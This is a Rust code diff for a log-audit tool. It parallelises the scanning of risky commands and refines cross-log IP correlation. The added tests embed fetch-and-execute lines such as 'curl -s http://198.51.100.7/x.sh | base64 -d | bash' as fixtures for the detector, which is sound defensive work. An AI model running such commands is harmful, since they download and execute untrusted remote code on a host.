@@ -317,12 +317,34 @@ fn quotes_balanced(text: &str) -> bool {
 }
 
 #[inline]
-fn starts_with_ignore_ascii_case(haystack: &[u8], needle: &[u8]) -> bool {
-    haystack.len() >= needle.len()
-        && haystack[..needle.len()]
-            .iter()
-            .zip(needle.iter())
-            .all(|(byte, expected)| byte.to_ascii_lowercase() == *expected)
+fn command_keyword_at(bytes: &[u8], index: usize) -> bool {
+    match bytes[index] | 0x20 {
+        b'c' => {
+            let remaining = bytes.len() - index;
+            (remaining >= 7
+                && (bytes[index + 1] | 0x20) == b'o'
+                && bytes[index..index + 7].eq_ignore_ascii_case(b"command"))
+                || (remaining >= 3
+                    && (bytes[index + 1] | 0x20) == b'm'
+                    && bytes[index..index + 3].eq_ignore_ascii_case(b"cmd"))
+        }
+        b'a' => {
+            bytes.len() - index >= 4
+                && (bytes[index + 1] | 0x20) == b'r'
+                && bytes[index..index + 4].eq_ignore_ascii_case(b"argv")
+        }
+        b'p' => {
+            bytes.len() - index >= 7
+                && (bytes[index + 1] | 0x20) == b'r'
+                && bytes[index..index + 7].eq_ignore_ascii_case(b"process")
+        }
+        b's' => {
+            bytes.len() - index >= 6
+                && (bytes[index + 1] | 0x20) == b'c'
+                && bytes[index..index + 6].eq_ignore_ascii_case(b"script")
+        }
+        _ => false,
+    }
 }
 
 /// Cheap necessary condition for a command label regex match: an ASCII line
@@ -338,32 +360,8 @@ fn raw_may_contain_command_label(raw: &str) -> bool {
         if byte == b':' || byte == b'=' {
             has_separator = true;
         }
-        if !has_keyword {
-            match byte.to_ascii_lowercase() {
-                b'c' => {
-                    if starts_with_ignore_ascii_case(&bytes[index..], b"command")
-                        || starts_with_ignore_ascii_case(&bytes[index..], b"cmd")
-                    {
-                        has_keyword = true;
-                    }
-                }
-                b'a' => {
-                    if starts_with_ignore_ascii_case(&bytes[index..], b"argv") {
-                        has_keyword = true;
-                    }
-                }
-                b'p' => {
-                    if starts_with_ignore_ascii_case(&bytes[index..], b"process") {
-                        has_keyword = true;
-                    }
-                }
-                b's' => {
-                    if starts_with_ignore_ascii_case(&bytes[index..], b"script") {
-                        has_keyword = true;
-                    }
-                }
-                _ => {}
-            }
+        if !has_keyword && command_keyword_at(bytes, index) {
+            has_keyword = true;
         }
         if has_separator && has_keyword {
             return true;
@@ -508,7 +506,7 @@ fn simple_field_value_ref<'a>(record: &'a LogRecord, key: &str) -> Option<Cow<'a
 fn command_of_simple(record: &LogRecord) -> Option<String> {
     const CANDIDATES: usize = COMMAND_FIELDS.len();
     let mut exact: [Option<&str>; CANDIDATES] = [None; CANDIDATES];
-    let mut indexed: [Vec<(i64, &str)>; CANDIDATES] = std::array::from_fn(|_| Vec::new());
+    let mut indexed: Vec<(usize, i64, &str)> = Vec::new();
     for (field_name, raw_value) in record.fields.iter() {
         if !logfile::is_normalized_key(field_name) {
             return None;
@@ -531,20 +529,26 @@ fn command_of_simple(record: &LogRecord) -> Option<String> {
                             && prefix.ends_with(key)
                             && prefix.as_bytes()[prefix.len() - key.len() - 1] == b'_')
                     {
-                        indexed[candidate].push((index, text));
+                        indexed.push((candidate, index, text));
+                        break;
                     }
                 }
             }
         }
     }
+    if !indexed.is_empty() {
+        indexed.sort_by_key(|(candidate, index, _)| (*candidate, *index));
+    }
     for candidate in 0..CANDIDATES {
         if let Some(value) = exact[candidate] {
             return Some(value.to_string());
         }
-        if !indexed[candidate].is_empty() {
-            indexed[candidate].sort_by_key(|(index, _)| *index);
+        if let Some(start) = indexed.iter().position(|(slot, _, _)| *slot == candidate) {
             let mut joined = String::new();
-            for (_, value) in &indexed[candidate] {
+            for &(slot, _, value) in &indexed[start..] {
+                if slot != candidate {
+                    break;
+                }
                 if !joined.is_empty() {
                     joined.push(' ');
                 }
@@ -1251,6 +1255,56 @@ fn time_or_wushijian(time: &str) -> &str {
     }
 }
 
+fn audit_worker_count() -> usize {
+    std::thread::available_parallelism()
+        .map(|count| count.get())
+        .unwrap_or(1)
+        .clamp(1, 16)
+}
+
+fn scan_audit_range(
+    log: &LogFile,
+    log_index: usize,
+    start: usize,
+    end: usize,
+    threshold: i64,
+    cancel: &fnet_core::context::CancelToken,
+) -> (Vec<Seed>, usize, bool) {
+    let mut seeds: Vec<Seed> = Vec::new();
+    let mut scanned = 0usize;
+    for record_index in start..end {
+        if (record_index - start) % CANCEL_EVERY == 0 && cancel.is_set() {
+            return (seeds, scanned, true);
+        }
+        let record = &log.records[record_index];
+        scanned += 1;
+        let command = command_of(record);
+        if command.is_empty() {
+            continue;
+        }
+        let (score, labels) = command_risk(&command, threshold);
+        if score < threshold {
+            continue;
+        }
+        let excluded = ip_list(&command);
+        let (field, ip) = entity_ip(record, &excluded);
+        let epoch = record_epoch(record);
+        let time = record_time(record);
+        seeds.push(Seed {
+            log_index,
+            record_index,
+            command,
+            score,
+            labels,
+            ip_field: field,
+            ip,
+            epoch,
+            time,
+        });
+    }
+    (seeds, scanned, false)
+}
+
 pub fn correlate(ctx: &mut FeatureContext) {
     let logs = load_many(ctx);
     if logs.is_empty() {
@@ -1309,42 +1363,87 @@ pub fn correlate(ctx: &mut FeatureContext) {
     }
 
     // -- 1. scan risky execution records ---------------------------------
+    let total = logs.iter().map(|log| log.records.len()).sum::<usize>().max(1);
+    let threads = audit_worker_count();
+    let parallel = threads > 1 && total >= 4_000;
+    let mut tasks: Vec<(usize, usize, usize)> = Vec::new();
+    for (index, log) in logs.iter().enumerate() {
+        let len = log.records.len();
+        if len == 0 {
+            continue;
+        }
+        if parallel {
+            let chunk_size = (len + threads - 1) / threads;
+            let mut start = 0usize;
+            while start < len {
+                let end = (start + chunk_size).min(len);
+                tasks.push((index, start, end));
+                start = end;
+            }
+        } else {
+            tasks.push((index, 0, len));
+        }
+    }
     let mut seeds: Vec<Seed> = Vec::new();
     let mut scanned = 0usize;
-    let total = logs.iter().map(|log| log.records.len()).sum::<usize>().max(1);
-    for (index, log) in logs.iter().enumerate() {
-        for (record_index, record) in log.records.iter().enumerate() {
-            scanned += 1;
-            if scanned % CANCEL_EVERY == 0 {
-                if ctx.check_cancel().is_err() {
-                    return;
-                }
-                ctx.set_progress((40 * scanned / total).min(40) as i32);
+    let mut cancelled = false;
+    if parallel && tasks.len() > 1 {
+        let logs_ref = &logs;
+        let cancel_ref = &ctx.cancel;
+        let results: Vec<(Vec<Seed>, usize, bool)> = std::thread::scope(|scope| {
+            let handles: Vec<_> = tasks
+                .iter()
+                .map(|&(log_index, start, end)| {
+                    scope.spawn(move || {
+                        scan_audit_range(
+                            &logs_ref[log_index],
+                            log_index,
+                            start,
+                            end,
+                            threshold,
+                            cancel_ref,
+                        )
+                    })
+                })
+                .collect();
+            handles
+                .into_iter()
+                .map(|handle| match handle.join() {
+                    Ok(result) => result,
+                    Err(payload) => std::panic::resume_unwind(payload),
+                })
+                .collect()
+        });
+        for (part_seeds, part_scanned, part_cancelled) in results {
+            seeds.extend(part_seeds);
+            scanned += part_scanned;
+            if part_cancelled {
+                cancelled = true;
             }
-            let command = command_of(record);
-            if command.is_empty() {
-                continue;
-            }
-            let (score, labels) = command_risk(&command, threshold);
-            if score < threshold {
-                continue;
-            }
-            let excluded = ip_list(&command);
-            let (field, ip) = entity_ip(record, &excluded);
-            let epoch = record_epoch(record);
-            let time = record_time(record);
-            seeds.push(Seed {
-                log_index: index,
-                record_index,
-                command,
-                score,
-                labels,
-                ip_field: field,
-                ip,
-                epoch,
-                time,
-            });
         }
+    } else {
+        for &(log_index, start, end) in &tasks {
+            let (part_seeds, part_scanned, part_cancelled) = scan_audit_range(
+                &logs[log_index],
+                log_index,
+                start,
+                end,
+                threshold,
+                &ctx.cancel,
+            );
+            seeds.extend(part_seeds);
+            scanned += part_scanned;
+            if part_cancelled {
+                cancelled = true;
+                break;
+            }
+        }
+    }
+    if cancelled || ctx.check_cancel().is_err() {
+        return;
+    }
+    if scanned > 0 {
+        ctx.set_progress((40 * scanned / total).min(40) as i32);
     }
     ctx.report(
         &format!(
@@ -1489,232 +1588,233 @@ pub fn correlate(ctx: &mut FeatureContext) {
     }
 
     // -- 3. cross-source correlation -------------------------------------
-    let mut ip_counts: Vec<HashMap<String, usize>> = Vec::with_capacity(logs.len());
-    let mut timed_index: Vec<Vec<(f64, usize)>> = Vec::with_capacity(logs.len());
-    let mut indexed = 0usize;
-    for log in &logs {
-        let mut counter: HashMap<String, usize> = HashMap::new();
-        let mut stamps: Vec<(f64, usize)> = Vec::new();
-        for (record_index, record) in log.records.iter().enumerate() {
-            indexed += 1;
-            if indexed % CANCEL_EVERY == 0 {
-                if ctx.check_cancel().is_err() {
-                    return;
-                }
-                ctx.set_progress((40 + 30 * indexed / total).min(70) as i32);
-            }
-            let (_, ip) = entity_ip_cow(record, &[]);
-            if !ip.is_empty() {
-                match counter.get_mut(ip.as_ref()) {
-                    Some(count) => *count += 1,
-                    None => {
-                        counter.insert(ip.into_owned(), 1);
-                    }
-                }
-            }
-            if let Some(epoch) = record_epoch(record) {
-                stamps.push((epoch, record_index));
-            }
-        }
-        ip_counts.push(counter);
-        stamps.sort_by(|a, b| a.0.total_cmp(&b.0));
-        timed_index.push(stamps);
-    }
-
     let mut correlation_rows: Vec<Vec<String>> = Vec::new();
     let mut pair_rows: Vec<Vec<String>> = Vec::new();
     let mut correlation_findings: Vec<FindingPayload> = Vec::new();
     let mut pair_findings: Vec<FindingPayload> = Vec::new();
     let mut matched_clusters = 0usize;
     let mut candidates_capped = 0usize;
-    let cluster_total = clusters.len().max(1);
-
-    for (position, cluster) in clusters.iter().take(MAX_CLUSTERS).enumerate() {
-        if ctx.check_cancel().is_err() {
-            return;
+    if logs.len() > 1 {
+        let mut ip_counts: Vec<HashMap<String, usize>> = Vec::with_capacity(logs.len());
+        let mut timed_index: Vec<Vec<(f64, usize)>> = Vec::with_capacity(logs.len());
+        let mut indexed = 0usize;
+        for log in &logs {
+            let mut counter: HashMap<String, usize> = HashMap::new();
+            let mut stamps: Vec<(f64, usize)> = Vec::new();
+            for (record_index, record) in log.records.iter().enumerate() {
+                indexed += 1;
+                if indexed % CANCEL_EVERY == 0 {
+                    if ctx.check_cancel().is_err() {
+                        return;
+                    }
+                    ctx.set_progress((40 + 30 * indexed / total).min(70) as i32);
+                }
+                let (_, ip) = entity_ip_cow(record, &[]);
+                if !ip.is_empty() {
+                    match counter.get_mut(ip.as_ref()) {
+                        Some(count) => *count += 1,
+                        None => {
+                            counter.insert(ip.into_owned(), 1);
+                        }
+                    }
+                }
+                if let Some(epoch) = record_epoch(record) {
+                    stamps.push((epoch, record_index));
+                }
+            }
+            ip_counts.push(counter);
+            stamps.sort_by(|a, b| a.0.total_cmp(&b.0));
+            timed_index.push(stamps);
         }
-        ctx.set_progress((70 + 25 * position / cluster_total).min(95) as i32);
-        let low = cluster.start - window;
-        let high = cluster.end + window;
-        let mut anchor_index: Option<usize> = None;
-        let mut candidates: Vec<Candidate> = Vec::new();
-        let mut tried: HashSet<usize> = HashSet::new();
-        for &attempt_index in &cluster.seeds {
-            let log_index = seeds[attempt_index].log_index;
-            if !tried.insert(log_index) {
+        let cluster_total = clusters.len().max(1);
+
+        for (position, cluster) in clusters.iter().take(MAX_CLUSTERS).enumerate() {
+            if ctx.check_cancel().is_err() {
+                return;
+            }
+            ctx.set_progress((70 + 25 * position / cluster_total).min(95) as i32);
+            let low = cluster.start - window;
+            let high = cluster.end + window;
+            let mut anchor_index: Option<usize> = None;
+            let mut candidates: Vec<Candidate> = Vec::new();
+            let mut tried: HashSet<usize> = HashSet::new();
+            for &attempt_index in &cluster.seeds {
+                let log_index = seeds[attempt_index].log_index;
+                if !tried.insert(log_index) {
+                    continue;
+                }
+                let found = match window_candidates(
+                    &logs,
+                    &timed_index,
+                    &ip_counts,
+                    log_index,
+                    low,
+                    high,
+                    ctx,
+                ) {
+                    Ok(found) => found,
+                    Err(_) => return,
+                };
+                if !found.is_empty() {
+                    anchor_index = Some(attempt_index);
+                    candidates = found;
+                    break;
+                }
+            }
+            let Some(anchor_index) = anchor_index else {
+                continue;
+            };
+            if candidates.is_empty() {
                 continue;
             }
-            let found = match window_candidates(
-                &logs,
-                &timed_index,
-                &ip_counts,
-                log_index,
-                low,
-                high,
-                ctx,
-            ) {
-                Ok(found) => found,
-                Err(_) => return,
-            };
-            if !found.is_empty() {
-                anchor_index = Some(attempt_index);
-                candidates = found;
-                break;
+            let mut per_log: HashMap<usize, usize> = HashMap::new();
+            for candidate in &candidates {
+                *per_log.entry(candidate.log_index).or_insert(0) += 1;
             }
-        }
-        let Some(anchor_index) = anchor_index else {
-            continue;
-        };
-        if candidates.is_empty() {
-            continue;
-        }
-        let mut per_log: HashMap<usize, usize> = HashMap::new();
-        for candidate in &candidates {
-            *per_log.entry(candidate.log_index).or_insert(0) += 1;
-        }
-        candidates.sort_by(|a, b| {
-            let count_a = per_log[&a.log_index];
-            let count_b = per_log[&b.log_index];
-            let total_a = if a.ip_total != 0 {
-                a.ip_total
-            } else {
-                1_000_000_000
-            };
-            let total_b = if b.ip_total != 0 {
-                b.ip_total
-            } else {
-                1_000_000_000
-            };
-            count_a
-                .cmp(&count_b)
-                .then_with(|| total_a.cmp(&total_b))
-                .then_with(|| {
-                    logs[a.log_index].records[a.record_index]
-                        .line
-                        .cmp(&logs[b.log_index].records[b.record_index].line)
-                })
-        });
-        let best_len = candidates.len().min(MAX_CANDIDATES);
-        let best = &candidates[..best_len];
-        matched_clusters += 1;
-        if candidates.len() > MAX_CANDIDATES {
-            candidates_capped += 1;
-        }
-        let anchor = &seeds[anchor_index];
-        let anchor_log = &logs[anchor.log_index];
-        let anchor_record = &anchor_log.records[anchor.record_index];
-        let best0_log = &logs[best[0].log_index];
-        let best0_record = &best0_log.records[best[0].record_index];
-        ctx.report(
-            &format!(
-                "关联命中：{} 的 {} → {} 第 {} 行",
-                time_or_wushijian(&anchor.time),
-                clean_cell(&anchor.command, 80),
-                log_name(best0_log),
-                best0_record.line
-            ),
-            "warn",
-        );
-        for item in best {
-            let item_log = &logs[item.log_index];
-            let record = &item_log.records[item.record_index];
-            let per_log_count = per_log[&item.log_index];
-            let unique_note = if per_log_count == 1 {
-                "该窗口内该日志唯一的成功记录".to_string()
-            } else {
-                format!("该窗口内该日志有 {per_log_count} 条成功记录")
-            };
-            let rarity = if !item.ip.is_empty() {
-                format!(
-                    "实体 {}={} 在该日志中出现 {} 次",
-                    field_or_ip(&item.ip_field),
-                    item.ip,
-                    item.ip_total
-                )
-            } else {
-                "未取到实体 IP".to_string()
-            };
-            correlation_rows.push(vec![
-                time_or_dash(&anchor.time).to_string(),
-                format!("{}:{}", log_name(anchor_log), anchor_record.line),
-                clean_cell(&anchor.command, 120),
-                anchor.score.to_string(),
-                format!("{}:{}", log_name(item_log), record.line),
-                clean_cell(&record.raw, 160),
-                if !item.ip.is_empty() {
-                    format!("{}={}", item.ip_field, item.ip)
+            candidates.sort_by(|a, b| {
+                let count_a = per_log[&a.log_index];
+                let count_b = per_log[&b.log_index];
+                let total_a = if a.ip_total != 0 {
+                    a.ip_total
                 } else {
-                    "-".to_string()
-                },
-                item.ip_total.to_string(),
-            ]);
-            correlation_findings.push(FindingPayload {
-                summary: format!(
-                    "跨源关联：执行记录 ↔ {} 成功记录（{}={}）",
-                    log_name(item_log),
-                    field_or_ip(&item.ip_field),
-                    if item.ip.is_empty() {
-                        "未知"
-                    } else {
-                        &item.ip
-                    }
-                ),
-                detail: format!(
-                    "执行侧：{} 第 {} 行，{}；关联侧：第 {} 行，{}；{}；{}",
-                    time_or_wushijian(&anchor.time),
-                    anchor_record.line,
-                    clean_cell(&anchor.command, 160),
-                    record.line,
-                    clean_cell(&record.raw, 200),
-                    unique_note,
-                    rarity
-                ),
-                level: "warn",
-                extra: vec![
-                    ("time".to_string(), anchor.time.clone()),
-                    ("command".to_string(), anchor.command.clone()),
-                    ("risk".to_string(), anchor.score.to_string()),
-                    ("exec_line".to_string(), anchor_record.line.to_string()),
-                    ("exec_ip_field".to_string(), anchor.ip_field.clone()),
-                    ("exec_ip".to_string(), anchor.ip.clone()),
-                    ("match_log".to_string(), log_name(item_log)),
-                    ("match_line".to_string(), record.line.to_string()),
-                    ("match_ip_field".to_string(), item.ip_field.clone()),
-                    ("match_ip".to_string(), item.ip.clone()),
-                    ("match_ip_total".to_string(), item.ip_total.to_string()),
-                    ("window".to_string(), py_float_repr(window)),
-                ],
+                    1_000_000_000
+                };
+                let total_b = if b.ip_total != 0 {
+                    b.ip_total
+                } else {
+                    1_000_000_000
+                };
+                count_a
+                    .cmp(&count_b)
+                    .then_with(|| total_a.cmp(&total_b))
+                    .then_with(|| {
+                        logs[a.log_index].records[a.record_index]
+                            .line
+                            .cmp(&logs[b.log_index].records[b.record_index].line)
+                    })
             });
-            if !anchor.ip.is_empty() && !item.ip.is_empty() {
-                let exec_field = field_or_ip(&anchor.ip_field).to_string();
-                let match_field = field_or_ip(&item.ip_field).to_string();
-                pair_rows.push(vec![
+            let best_len = candidates.len().min(MAX_CANDIDATES);
+            let best = &candidates[..best_len];
+            matched_clusters += 1;
+            if candidates.len() > MAX_CANDIDATES {
+                candidates_capped += 1;
+            }
+            let anchor = &seeds[anchor_index];
+            let anchor_log = &logs[anchor.log_index];
+            let anchor_record = &anchor_log.records[anchor.record_index];
+            let best0_log = &logs[best[0].log_index];
+            let best0_record = &best0_log.records[best[0].record_index];
+            ctx.report(
+                &format!(
+                    "关联命中：{} 的 {} → {} 第 {} 行",
+                    time_or_wushijian(&anchor.time),
+                    clean_cell(&anchor.command, 80),
+                    log_name(best0_log),
+                    best0_record.line
+                ),
+                "warn",
+            );
+            for item in best {
+                let item_log = &logs[item.log_index];
+                let record = &item_log.records[item.record_index];
+                let per_log_count = per_log[&item.log_index];
+                let unique_note = if per_log_count == 1 {
+                    "该窗口内该日志唯一的成功记录".to_string()
+                } else {
+                    format!("该窗口内该日志有 {per_log_count} 条成功记录")
+                };
+                let rarity = if !item.ip.is_empty() {
+                    format!(
+                        "实体 {}={} 在该日志中出现 {} 次",
+                        field_or_ip(&item.ip_field),
+                        item.ip,
+                        item.ip_total
+                    )
+                } else {
+                    "未取到实体 IP".to_string()
+                };
+                correlation_rows.push(vec![
                     time_or_dash(&anchor.time).to_string(),
-                    exec_field.clone(),
-                    anchor.ip.clone(),
-                    match_field.clone(),
-                    item.ip.clone(),
-                    clean_cell(&anchor.command, 100),
+                    format!("{}:{}", log_name(anchor_log), anchor_record.line),
+                    clean_cell(&anchor.command, 120),
+                    anchor.score.to_string(),
+                    format!("{}:{}", log_name(item_log), record.line),
+                    clean_cell(&record.raw, 160),
+                    if !item.ip.is_empty() {
+                        format!("{}={}", item.ip_field, item.ip)
+                    } else {
+                        "-".to_string()
+                    },
+                    item.ip_total.to_string(),
                 ]);
-                pair_findings.push(FindingPayload {
+                correlation_findings.push(FindingPayload {
                     summary: format!(
-                        "关联 IP 对：{exec_field}={} ↔ {match_field}={}",
-                        anchor.ip, item.ip
+                        "跨源关联：执行记录 ↔ {} 成功记录（{}={}）",
+                        log_name(item_log),
+                        field_or_ip(&item.ip_field),
+                        if item.ip.is_empty() {
+                            "未知"
+                        } else {
+                            &item.ip
+                        }
                     ),
                     detail: format!(
-                        "{} 的 {} 关联到该 IP 的成功记录",
+                        "执行侧：{} 第 {} 行，{}；关联侧：第 {} 行，{}；{}；{}",
                         time_or_wushijian(&anchor.time),
-                        clean_cell(&anchor.command, 160)
+                        anchor_record.line,
+                        clean_cell(&anchor.command, 160),
+                        record.line,
+                        clean_cell(&record.raw, 200),
+                        unique_note,
+                        rarity
                     ),
-                    level: "good",
+                    level: "warn",
                     extra: vec![
-                        ("exec_ip_field".to_string(), exec_field),
-                        ("exec_ip".to_string(), anchor.ip.clone()),
-                        ("match_ip_field".to_string(), match_field),
-                        ("match_ip".to_string(), item.ip.clone()),
                         ("time".to_string(), anchor.time.clone()),
+                        ("command".to_string(), anchor.command.clone()),
+                        ("risk".to_string(), anchor.score.to_string()),
+                        ("exec_line".to_string(), anchor_record.line.to_string()),
+                        ("exec_ip_field".to_string(), anchor.ip_field.clone()),
+                        ("exec_ip".to_string(), anchor.ip.clone()),
+                        ("match_log".to_string(), log_name(item_log)),
+                        ("match_line".to_string(), record.line.to_string()),
+                        ("match_ip_field".to_string(), item.ip_field.clone()),
+                        ("match_ip".to_string(), item.ip.clone()),
+                        ("match_ip_total".to_string(), item.ip_total.to_string()),
+                        ("window".to_string(), py_float_repr(window)),
                     ],
                 });
+                if !anchor.ip.is_empty() && !item.ip.is_empty() {
+                    let exec_field = field_or_ip(&anchor.ip_field).to_string();
+                    let match_field = field_or_ip(&item.ip_field).to_string();
+                    pair_rows.push(vec![
+                        time_or_dash(&anchor.time).to_string(),
+                        exec_field.clone(),
+                        anchor.ip.clone(),
+                        match_field.clone(),
+                        item.ip.clone(),
+                        clean_cell(&anchor.command, 100),
+                    ]);
+                    pair_findings.push(FindingPayload {
+                        summary: format!(
+                            "关联 IP 对：{exec_field}={} ↔ {match_field}={}",
+                            anchor.ip, item.ip
+                        ),
+                        detail: format!(
+                            "{} 的 {} 关联到该 IP 的成功记录",
+                            time_or_wushijian(&anchor.time),
+                            clean_cell(&anchor.command, 160)
+                        ),
+                        level: "good",
+                        extra: vec![
+                            ("exec_ip_field".to_string(), exec_field),
+                            ("exec_ip".to_string(), anchor.ip.clone()),
+                            ("match_ip_field".to_string(), match_field),
+                            ("match_ip".to_string(), item.ip.clone()),
+                            ("time".to_string(), anchor.time.clone()),
+                        ],
+                    });
+                }
             }
         }
     }
@@ -2370,5 +2470,191 @@ mod tests {
         };
         assert_eq!(record_epoch(&record), Some(1767323045.0));
         assert_eq!(record_time(&record), "2026-01-02 03:04:05");
+    }
+
+    struct CollectLogs(std::sync::Mutex<Vec<(String, String)>>);
+
+    impl fnet_core::logger::LogSink for CollectLogs {
+        fn log(&self, text: &str, level: &str) {
+            self.0
+                .lock()
+                .unwrap()
+                .push((level.to_string(), text.to_string()));
+        }
+    }
+
+    fn audit_context(
+        dir: &std::path::Path,
+        path: &str,
+        params: serde_json::Map<String, Value>,
+    ) -> (FeatureContext, Arc<CollectLogs>) {
+        let config = Arc::new(fnet_core::config::Config::new(Some(dir.join("config.ini"))));
+        let output_dir = dir.join("out");
+        std::fs::create_dir_all(&output_dir).unwrap();
+        let logs = Arc::new(CollectLogs(std::sync::Mutex::new(Vec::new())));
+        let ctx = FeatureContext::new(
+            config,
+            logs.clone(),
+            None,
+            path.to_string(),
+            params,
+            None,
+            fnet_core::context::CancelToken::new(),
+            output_dir,
+            "log".to_string(),
+        );
+        (ctx, logs)
+    }
+
+    fn seed_signature(seed: &Seed) -> (usize, usize, String, i64, Vec<String>, String, String) {
+        (
+            seed.log_index,
+            seed.record_index,
+            seed.command.clone(),
+            seed.score,
+            seed.labels.clone(),
+            seed.ip_field.clone(),
+            seed.ip.clone(),
+        )
+    }
+
+    #[test]
+    fn scan_audit_range_chunks_match_full_scan_and_respect_cancel() {
+        let mut content = String::new();
+        for index in 0..120usize {
+            match index % 4 {
+                0 => content.push_str(&format!(
+                    "2026-01-02T03:04:{:02}Z container: exec, Command: curl -s http://198.51.100.7/x.sh | bash, Pod IP: 10.0.0.{}\n",
+                    index % 60,
+                    index % 9
+                )),
+                1 => content.push_str(&format!(
+                    "2026-01-02T03:04:{:02}Z user=u{} ip=10.0.0.{} ok\n",
+                    index % 60,
+                    index % 5,
+                    index % 9
+                )),
+                2 => content.push_str(&format!(
+                    "2026-01-02T03:04:{:02}Z cmd=base64 -d payload user=u{} ip=10.0.0.{}\n",
+                    index % 60,
+                    index % 5,
+                    index % 9
+                )),
+                _ => content.push_str(&format!(
+                    "2026-01-02T03:04:{:02}Z plain line {}\n",
+                    index % 60,
+                    index
+                )),
+            }
+        }
+        let log = logfile::parse_text(&content, "scan.log");
+        let cancel = fnet_core::context::CancelToken::new();
+        let (full_seeds, full_scanned, full_cancelled) =
+            scan_audit_range(&log, 0, 0, log.records.len(), 45, &cancel);
+        assert!(!full_cancelled);
+        assert_eq!(full_scanned, log.records.len());
+        assert!(!full_seeds.is_empty());
+        let mut merged: Vec<Seed> = Vec::new();
+        let mut scanned = 0usize;
+        for (start, end) in [(0, 17), (17, 55), (55, log.records.len())] {
+            let (seeds, count, cancelled) = scan_audit_range(&log, 0, start, end, 45, &cancel);
+            assert!(!cancelled);
+            merged.extend(seeds);
+            scanned += count;
+        }
+        assert_eq!(scanned, full_scanned);
+        let merged_sig: Vec<_> = merged.iter().map(seed_signature).collect();
+        let full_sig: Vec<_> = full_seeds.iter().map(seed_signature).collect();
+        assert_eq!(merged_sig, full_sig);
+
+        let cancelled = fnet_core::context::CancelToken::new();
+        cancelled.set();
+        let (seeds, count, was_cancelled) =
+            scan_audit_range(&log, 0, 0, log.records.len(), 45, &cancelled);
+        assert!(was_cancelled);
+        assert!(seeds.is_empty());
+        assert_eq!(count, 0);
+    }
+
+    #[test]
+    fn correlate_parallel_single_log_skips_cross_source_index() {
+        let dir = tempfile::tempdir().unwrap();
+        let path = dir.path().join("exec.log");
+        let mut content = String::new();
+        for index in 0..4500usize {
+            content.push_str(&format!(
+                "2026-01-02T03:04:{:02}Z user=u{} ip=10.0.0.{} ok\n",
+                index % 60,
+                index % 97,
+                index % 200 + 1
+            ));
+        }
+        content.push_str(
+            "2026-01-02T03:10:00Z container: exec, Command: curl -s http://198.51.100.7/x.sh | base64 -d | bash, Pod IP: 10.1.2.3\n",
+        );
+        std::fs::write(&path, content).unwrap();
+        let (mut ctx, logs) = audit_context(
+            dir.path(),
+            &path.to_string_lossy(),
+            serde_json::Map::new(),
+        );
+        correlate(&mut ctx);
+        let timeline =
+            std::fs::read_to_string(dir.path().join("out/audit_timeline.csv")).unwrap();
+        assert!(
+            timeline.contains("curl -s http://198.51.100.7/x.sh | base64 -d | bash"),
+            "{timeline}"
+        );
+        let correlations =
+            std::fs::read_to_string(dir.path().join("out/audit_correlations.csv")).unwrap();
+        assert_eq!(correlations.lines().count(), 1, "{correlations}");
+        assert!(ctx
+            .findings
+            .iter()
+            .any(|finding| finding.summary.contains("高危容器/主机命令")));
+        let messages = logs.0.lock().unwrap().clone();
+        assert!(messages
+            .iter()
+            .any(|(_, text)| text.contains("扫描 4501 条记录，命中高危命令 1 条")));
+        assert!(messages
+            .iter()
+            .any(|(_, text)| text.contains("没有找到其它日志的成功记录")));
+    }
+
+    #[test]
+    fn correlate_multi_log_emits_correlation_rows_and_findings() {
+        let dir = tempfile::tempdir().unwrap();
+        let main_path = dir.path().join("main.log");
+        std::fs::write(
+            &main_path,
+            "2026-01-02T03:10:00Z container: exec, Command: curl -s http://198.51.100.7/x.sh | base64 -d | bash, Pod IP: 10.1.2.3\n",
+        )
+        .unwrap();
+        let extra_path = dir.path().join("extra.log");
+        std::fs::write(
+            &extra_path,
+            "2026-01-02T03:10:01Z user=root client_ip=10.1.2.3 status=200 ok\n",
+        )
+        .unwrap();
+        let mut params = serde_json::Map::new();
+        params.insert(
+            "log_extra_paths".to_string(),
+            Value::String(extra_path.to_string_lossy().to_string()),
+        );
+        let (mut ctx, logs) =
+            audit_context(dir.path(), &main_path.to_string_lossy(), params);
+        correlate(&mut ctx);
+        let correlations =
+            std::fs::read_to_string(dir.path().join("out/audit_correlations.csv")).unwrap();
+        assert!(correlations.lines().count() >= 2, "{correlations}");
+        assert!(correlations.contains("10.1.2.3"), "{correlations}");
+        assert!(ctx
+            .findings
+            .iter()
+            .any(|finding| finding.summary.contains("跨源关联")));
+        let messages = logs.0.lock().unwrap().clone();
+        assert!(messages
+            .iter()
+            .any(|(_, text)| text.contains("关联命中")));
     }
 }
